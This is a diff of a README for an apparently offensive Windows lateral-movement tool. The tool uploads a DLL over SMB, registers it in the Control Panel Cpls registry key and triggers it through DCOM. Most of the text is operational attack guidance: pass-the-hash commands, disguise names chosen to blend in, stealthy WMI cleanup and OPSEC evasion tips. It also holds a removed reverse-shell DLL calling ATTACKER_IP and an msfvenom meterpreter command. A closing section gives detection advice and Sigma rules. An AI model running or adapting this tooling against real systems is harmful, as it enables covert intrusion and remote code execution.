@@ -18,22 +18,23 @@ This technique abuses the `COpenControlPanel` DCOM object to trigger loading of 
 | IID | `{D11AD862-66DE-4DF4-BF6C-1F5621996AF1}` (IOpenControlPanel) |
 | Method | `Open(LPCWSTR pszName, LPCWSTR pszPage, IUnknown* punkSite)` |
 | Registry | `HKCU\Software\Microsoft\Windows\CurrentVersion\Control Panel\Cpls` |
+| Registry (Alt) | `HKLM\Software\Microsoft\Windows\CurrentVersion\Control Panel\Cpls` |
 | Process | DLL loads in `dllhost.exe` (COM Surrogate) |
 
 ## How It Works
 
 ```
 ┌─────────────┐     SMB (445)      ┌─────────────┐
-│   Attacker  │ ──────────────────▶│   Target    │
+│   Attacker  │ ──────────────────►│   Target    │
 │             │     Upload DLL     │             │
 └─────────────┘                    └─────────────┘
        │                                  │
        │         Remote Registry          │
-       │ ────────────────────────────────▶│ Register in
+       │ ────────────────────────────────►│ Register in
        │         (port 445)               │ Control Panel\Cpls
        │                                  │
        │            DCOM                  │
-       │ ────────────────────────────────▶│ IOpenControlPanel::Open()
+       │ ────────────────────────────────►│ IOpenControlPanel::Open()
        │      (port 135 + dynamic)        │
        │                                  ▼
        │                           ┌─────────────┐
@@ -41,6 +42,21 @@ This technique abuses the `COpenControlPanel` DCOM object to trigger loading of 
        │                           │ loads DLL   │
        │                           └─────────────┘
 ```
+
+### Execution Flow
+
+1. **Upload DLL** to target via SMB (C$ share) - default: `C:\Windows\System32`
+2. **Register DLL** path in Control Panel registry (HKCU or HKLM)
+3. **Trigger via DCOM** - `IOpenControlPanel::Open()` enumerates all registered CPLs
+4. **DLL executes** in `dllhost.exe` context
+5. **(Optional) Cleanup** - Terminate dllhost, remove registry, delete DLL
+
+### Key Findings
+
+- **First trigger initializes** COpenControlPanel (may not load DLL immediately)
+- **Subsequent triggers** reliably load the DLL
+- **Both HKCU and HKLM** work for remote triggering
+- **No cmd.exe/powershell.exe** spawned - stealthy execution
 
 ## Requirements
 
@@ -60,85 +76,143 @@ pip install impacket
 ### Command Line Format
 
 ```
-pythodcomcpl2dllexc.py [[domain/]username[:password]@]<target> [options]
+python3 cpl_dcom_trigger.py -i <target> -u <user> -p <password> [options]
 ```
 
-### Actions
+### Required Arguments
 
-| Action | Description |
-|--------|-------------|
-| `--execute` | Full chain: upload + register + trigger |
-| `--upload` | Upload DLL to target only |
-| `--register` | Register DLL path in registry only |
-| `--trigger` | Trigger DCOM to load registered CPLs |
-| `--cleanup` | Remove registry entry and delete DLL |
+| Argument | Description |
+|----------|-------------|
+| `-i, --target` | Target IP address |
+| `-u, --username` | Username |
+| `-p, --password` | Password (or use `-H` for hash) |
 
-### Options
+### Authentication Options
 
 | Option | Description |
 |--------|-------------|
-| `--dll FILE` | Local DLL file to upload |
-| `--remote-path PATH` | Remote path for DLL on target |
-| `--name NAME` | Registry value name (default: random) |
-| `-hashes LMHASH:NTHASH` | Use NTLM hash authentication |
-| `-v, --verbose` | Verbose output |
-| `-debug` | Debug output |
+| `-p, --password` | Password |
+| `-H, --hashes` | NTLM hashes (`LMHASH:NTHASH` or `:NTHASH`) |
+| `-d, --domain` | Domain name |
+
+### Execution Options
+
+| Option | Description |
+|--------|-------------|
+| `-f, --file` | Local DLL file to upload |
+| `-n, --name` | DLL filename on target (default: `paboressvc.dll` / `diagsrvc.dll`) |
+| `--upload-path` | Custom upload directory (default: `C:\Windows\System32`) |
+| `--reg-name` | Registry value name (default: `PrintAssistant` / `DiagnosticsService`) |
+| `--hklm` | Use HKLM instead of HKCU (default: HKCU) |
+| `--init` | Run init trigger first (for first-time setup) |
+| `--trigger-only` | Only trigger (skip upload/register) |
+| `--timeout` | DCOM call timeout in seconds (default: 5) |
+
+### Cleanup Options
+
+| Option | Description |
+|--------|-------------|
+| `--cleanup` | Cleanup after execution |
+| `--cleanup-only` | Only cleanup (no execution) |
+| `--cleanup-registry` | Cleanup registry entry only |
+| `--cleanup-file` | Cleanup file only |
+| `--clean-path` | File path for cleanup (overrides default) |
+
+### Default Names
+
+| Hive | DLL Name | Registry Name |
+|------|----------|---------------|
+| HKCU | `paboressvc.dll` | `PrintAssistant` |
+| HKLM | `diagsrvc.dll` | `DiagnosticsService` |
 
 ## Examples
 
-### Full Execution (Upload + Register + Trigger)
+### Basic Execution (HKCU)
 
 ```bash
-# With password
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll
-
-# With NTLM hash
-python dcomcpl2dllexc.py CORP/admin@192.168.1.10 -hashes :aad3b435b51404eeaad3b435b51404ee --execute --dll payload.dll
-
-# Specify remote path
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll --remote-path 'C:\ProgramData\update.dll'
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' -f payload.dll
 ```
 
-### Use Existing DLL on Target
+Uploads to `C:\Windows\System32\paboressvc.dll`, registers as `PrintAssistant` in HKCU.
+
+### Use HKLM
 
 ```bash
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --remote-path 'C:\Windows\Temp\existing.dll'
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' -f payload.dll --hklm
 ```
 
-### Step-by-Step Execution
+Uploads to `C:\Windows\System32\diagsrvc.dll`, registers as `DiagnosticsService` in HKLM.
+
+### Custom DLL Name and Path
 
 ```bash
-# 1. Upload DLL
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
-
-# 2. Register in registry
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
-
-# 3. Trigger via DCOM
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --trigger
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' \
+    -f payload.dll -n updatesvc.dll --upload-path 'C:\ProgramData'
 ```
 
-### Cleanup
+### Pass-the-Hash
 
 ```bash
-# Remove registry entry and delete DLL
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --cleanup --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin \
+    -H :aad3b435b51404eeaad3b435b51404ee -f payload.dll
 ```
 
-### Persistence Only (No Trigger)
+### First-Time Setup (Init Trigger)
 
 ```bash
-# Upload and register, but don't trigger - DLL will load when user opens Control Panel
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
-python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name updater
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' \
+    -f payload.dll --init
 ```
 
-## Creating a Payload DLL
+Use `--init` on first execution to initialize the COpenControlPanel COM object.
 
-### Simple MessageBox DLL (for testing)
+### Trigger Only (DLL Already Registered)
+
+```bash
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --trigger-only
+```
+
+### Execute with Cleanup
+
+```bash
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' \
+    -f payload.dll --cleanup
+```
+
+### Cleanup Only (Default Names)
+
+```bash
+# HKCU cleanup
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --cleanup-only
+
+# HKLM cleanup
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --cleanup-only --hklm
+```
+
+### Cleanup with Custom Path
+
+```bash
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' \
+    --cleanup-only --clean-path 'C:\ProgramData\updatesvc.dll' --reg-name CustomEntry
+```
+
+## Cleanup Process
+
+The cleanup process:
+
+1. **Finds** COpenControlPanel dllhost.exe processes via WMI query
+2. **Terminates** them using `Win32_Process.Terminate()` method (pure WMI, no cmd.exe)
+3. **Removes** registry entry from Control Panel\Cpls
+4. **Deletes** DLL file via SMB
+
+This approach is stealthier than using `taskkill` or service creation.
+
+## Creating Payload DLLs
+
+### Simple Test DLL (MessageBox)
 
 ```c
-// payload.c
+// test.c
 #include <windows.h>
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
@@ -151,41 +225,28 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
 
 Compile:
 ```bash
-x86_64-w64-mingw32-gcc -shared -o payload.dll payload.c
+x86_64-w64-mingw32-gcc -shared -o test.dll test.c
 ```
 
-### Reverse Shell DLL
+### Proof-of-Concept DLL (Creates File)
 
 ```c
-// reverse_shell.c
+// poc.c
 #include <windows.h>
-#include <winsock2.h>
-
-#pragma comment(lib, "ws2_32")
+#include <stdio.h>
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
     if (fdwReason == DLL_PROCESS_ATTACH) {
-        WSADATA wsa;
-        SOCKET sock;
-        struct sockaddr_in server;
-        STARTUPINFO si;
-        PROCESS_INFORMATION pi;
-        
-        WSAStartup(MAKEWORD(2,2), &wsa);
-        sock = WSASocket(AF_INET, SOCK_STREAM, IPPROTO_TCP, NULL, 0, 0);
-        
-        server.sin_family = AF_INET;
-        server.sin_port = htons(4444);
-        server.sin_addr.s_addr = inet_addr("ATTACKER_IP");
-        
-        connect(sock, (struct sockaddr*)&server, sizeof(server));
-        
-        memset(&si, 0, sizeof(si));
-        si.cb = sizeof(si);
-        si.dwFlags = STARTF_USESTDHANDLES;
-        si.hStdInput = si.hStdOutput = si.hStdError = (HANDLE)sock;
-        
-        CreateProcess(NULL, "cmd.exe", NULL, NULL, TRUE, 0, NULL, NULL, &si, &pi);
+        FILE *f = fopen("C:\\Windows\\Temp\\cpl_triggered.txt", "a");
+        if (f) {
+            SYSTEMTIME st;
+            GetLocalTime(&st);
+            fprintf(f, "[%04d-%02d-%02d %02d:%02d:%02d] CPL DLL Loaded! PID: %d\n",
+                    st.wYear, st.wMonth, st.wDay,
+                    st.wHour, st.wMinute, st.wSecond,
+                    GetCurrentProcessId());
+            fclose(f);
+        }
     }
     return TRUE;
 }
@@ -204,23 +265,32 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.5 LPORT=4444 -f 
 Monitor for new values in:
 - `HKCU\Software\Microsoft\Windows\CurrentVersion\Control Panel\Cpls`
 - `HKLM\Software\Microsoft\Windows\CurrentVersion\Control Panel\Cpls`
-- `HKLM\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Control Panel\Cpls`
 
 ### Process Monitoring
 
-- `dllhost.exe` loading unusual DLLs
+- `dllhost.exe` loading unusual DLLs from non-standard paths
+- `dllhost.exe` with command line containing `{06622D85-6856-4460-8DE1-A81921B41C4B}`
 - `dllhost.exe` with network connections
-- 32-bit `dllhost.exe` on 64-bit systems (loads 32-bit DLLs)
 
 ### Network Indicators
 
+- DCOM traffic to COpenControlPanel object (CLSID: `06622D85-6856-4460-8DE1-A81921B41C4B`)
 - Remote Registry service access
-- DCOM traffic to COpenControlPanel object
+- SMB file writes to System32 or other directories
+
+### Event IDs
+
+| Event ID | Source | Description |
+|----------|--------|-------------|
+| 4657 | Security | Registry value modified |
+| 4688 | Security | Process creation (dllhost.exe) |
+| 5145 | Security | SMB share access |
+| 7045 | System | Service installed (if using service-based cleanup) |
 
 ### Sigma Rule Example
 
 ```yaml
-title: CPL DCOM Trigger - Suspicious Control Panel Registry Modification
+title: CPL DCOM Trigger - Control Panel Registry Modification
 status: experimental
 logsource:
     product: windows
@@ -228,30 +298,47 @@ logsource:
 detection:
     selection:
         TargetObject|contains: '\Control Panel\Cpls'
-    condition: selection
+    filter:
+        Image|endswith:
+            - '\msiexec.exe'
+            - '\setup.exe'
+    condition: selection and not filter
 falsepositives:
     - Legitimate software installation
 level: high
 ```
 
-## Limitations
-
-- Requires administrative credentials
-- Requires Remote Registry service (usually enabled by default)
-- DCOM uses dynamic ports (may be blocked by firewall)
-- DLL must be compatible with dllhost.exe architecture
+```yaml
+title: CPL DCOM Trigger - Suspicious DllHost CommandLine
+status: experimental
+logsource:
+    product: windows
+    category: process_creation
+detection:
+    selection:
+        Image|endswith: '\dllhost.exe'
+        CommandLine|contains: '06622D85-6856-4460-8DE1-A81921B41C4B'
+    condition: selection
+falsepositives:
+    - Legitimate Control Panel usage (rare for this specific CLSID)
+level: medium
+```
 
 ## OPSEC Considerations
 
-1. **DLL Location**: Consider using less suspicious paths like `C:\ProgramData\` instead of `C:\Windows\Temp\`
+1. **DLL Location**: Use legitimate-looking paths like `C:\Windows\System32` or `C:\ProgramData`
 
-2. **Registry Name**: Use legitimate-looking names like `NetworkProvider` or `SecurityUpdate`
+2. **DLL Name**: Use names that blend in (default names are designed for this)
 
-3. **Cleanup**: Always cleanup after operation to reduce forensic artifacts
+3. **Registry Name**: Use legitimate-looking names like `PrintAssistant` or `DiagnosticsService`
 
-4. **DLL Signing**: Unsigned DLLs may trigger security alerts
+4. **Cleanup**: Always cleanup after operation to reduce forensic artifacts
 
-5. **Network Traffic**: DCOM traffic pattern may be detected by network monitoring
+5. **DLL Signing**: Unsigned DLLs may trigger security alerts (consider signing)
+
+6. **First Trigger**: Use `--init` flag to warm up the COM object before the actual payload
+
+7. **Timing**: The DCOM call may timeout - this is expected and doesn't indicate failure
 
 ## Troubleshooting
 
@@ -264,24 +351,41 @@ level: high
 
 - Check network connectivity
 - Verify DCOM is enabled on target
-- Check firewall rules for RPC/DCOM ports
+- Check firewall rules for RPC/DCOM ports (135, 445, dynamic)
 
 ### DLL Not Loading
 
-- Verify DLL architecture matches (x64 vs x86)
+- Verify DLL architecture matches target (x64 vs x86)
 - Check DLL dependencies
 - Verify registry path is correct
+- Try using `--init` flag for first-time setup
+- Run trigger twice (first initializes, second executes)
 
-### DCOM Connection Failed
+### DCOM Connection Timeout
 
-- Verify credentials
-- Check if DCOM is enabled: `dcomcnfg.exe` on target
-- Verify firewall allows DCOM traffic
+- This is often expected behavior
+- The DLL may still load despite timeout
+- Check target for proof of execution
+
+### Cleanup Fails - File in Use
+
+- The dllhost.exe process holds the DLL
+- Tool will attempt to terminate it via WMI
+- If still fails, wait for COM timeout (~5-10 min) or manually kill
+
+## Limitations
+
+- Requires administrative credentials
+- Requires Remote Registry service (usually enabled by default)
+- DCOM uses dynamic ports (may be blocked by firewall)
+- DLL must be compatible with dllhost.exe architecture (x64/x86)
+- First trigger may only initialize COM object (use `--init` or trigger twice)
 
 ## References
 
 - [Kaspersky Research: Lateral Movement via DCOM](https://securelist.com/lateral-movement-via-dcom-abusing-control-panel/118232/)
 - [MITRE ATT&CK T1218.002 - Control Panel](https://attack.mitre.org/techniques/T1218/002/)
+- [MITRE ATT&CK T1021.003 - DCOM](https://attack.mitre.org/techniques/T1021/003/)
 - [Microsoft: Control Panel Items](https://learn.microsoft.com/en-us/windows/win32/shell/control-panel-applications)
 - [Microsoft: IOpenControlPanel Interface](https://learn.microsoft.com/en-us/windows/win32/api/shobjidl_core/nn-shobjidl_core-iopencontrolpanel)
 
